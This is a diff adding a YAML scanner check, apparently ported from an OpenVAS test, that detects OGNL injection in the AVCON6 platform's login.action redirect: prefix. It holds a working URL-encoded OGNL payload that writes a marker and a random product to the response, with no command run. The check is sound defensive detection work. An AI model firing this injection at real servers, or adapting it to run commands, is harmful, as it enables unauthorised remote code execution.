@@ -1,0 +1,62 @@
+# AVCON6 Systems Management Platform — OGNL injection through the redirect: prefix of login.action
+#
+# The AVCON6 management platform is built on Apache Struts 2 and evaluates the OGNL expression carried by
+# the "redirect:" action prefix of /login.action, which gives remote code execution to anyone who can reach it.
+#
+# Detection (benign): GET /login.action?redirect:${...} where the expression writes "NOCTIS" followed by the
+# product of two random numbers to the HTTP response. The product never appears in the request, so a reflecting
+# server is not reported. No command is run on the host. The payload carries URL escapes, so it is sent verbatim
+# over tcp_connect. QoD 97 (an expression evaluated by the server).
+#
+# Source: OpenVAS/Greenbone NVT 2019/epross/gb_avcon_smp_rce_vuln.nasl (GPL-2.0-only).
+uid: 617e42a6-a619-49b3-be05-67d20760b5ca
+name: "AVCON6 Systems Management Platform login.action OGNL injection"
+description: |
+  The AVCON6 Systems Management Platform evaluates the OGNL expression in the "redirect:" prefix of its
+  /login.action URL, so an unauthenticated request runs code in the application server.
+
+  The test sends login.action with a redirect: expression that writes "NOCTIS" and the product of two random
+  numbers to the response, and reports the finding when that product comes back. The product never appears in
+  the request, so a server that reflects the URL is not reported. No command is run on the host.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [avcon6, struts, ognl, rce, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://struts.apache.org/"
+  # OpenVAS/Greenbone NASL 2019/epross/gb_avcon_smp_rce_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: expr
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ path: "/login.action?redirect:${%23matt%3d%23context.get(%27com.opensymphony.xwork2.dispatcher.HttpServletResponse%27),%23matt.getWriter().println(%27NOCTIS%27%2b(" + a + "*" + b + ")),%23matt.getWriter().flush(),%23matt.getWriter().close()}", product: "NOCTIS" + (a * b) }
+    store_as: ex
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{ex.path}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: resp
+
+  - id: report
+    action: match
+    source: resp.banner
+    pattern: "NOCTIS[0-9]+"
+    condition: "resp.connected && type_of(resp.banner) == \"string\" && stridx(resp.banner, ex.product) >= 0"
+    on_match:
+      finding:
+        title: "AVCON6 login.action OGNL injection"
+        description: "login.action evaluated the OGNL expression of the redirect: prefix: a request that printed a product of two random numbers to the response got the product back, so any client can run code in the application server."
+        remediation: "Apply the vendor fix and upgrade the underlying Apache Struts 2; do not expose the management platform to untrusted networks."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "GET /login.action with a redirect: OGNL expression returned {{ex.product}}"
+      stop: true
